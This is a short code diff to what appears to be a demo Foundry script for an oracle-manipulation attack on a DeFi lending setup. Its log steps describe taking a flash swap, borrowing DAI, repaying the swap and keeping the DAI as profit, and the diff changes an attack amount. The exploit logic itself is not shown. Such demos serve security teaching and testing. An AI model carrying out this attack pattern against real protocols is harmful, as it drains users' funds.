@@ -11,7 +11,6 @@ contract DemoOracleAttack is Script {
     Attacker_Oracle public attacker;
     
     function run() external {
-        vm.startBroadcast();
         
         address deployer = msg.sender;
         
@@ -70,7 +69,7 @@ contract DemoOracleAttack is Script {
         console("  Step 5: Repay flash swap");
         console("  Step 6: Keep borrowed DAI as profit!");
         
-        try attacker.attack(20000 * 1e18, 15000 * 1e18) {
+        try attacker.attack(20000 * 1e18, 10000 * 1e18) {
             console("");
             console("Attack successful!");
             
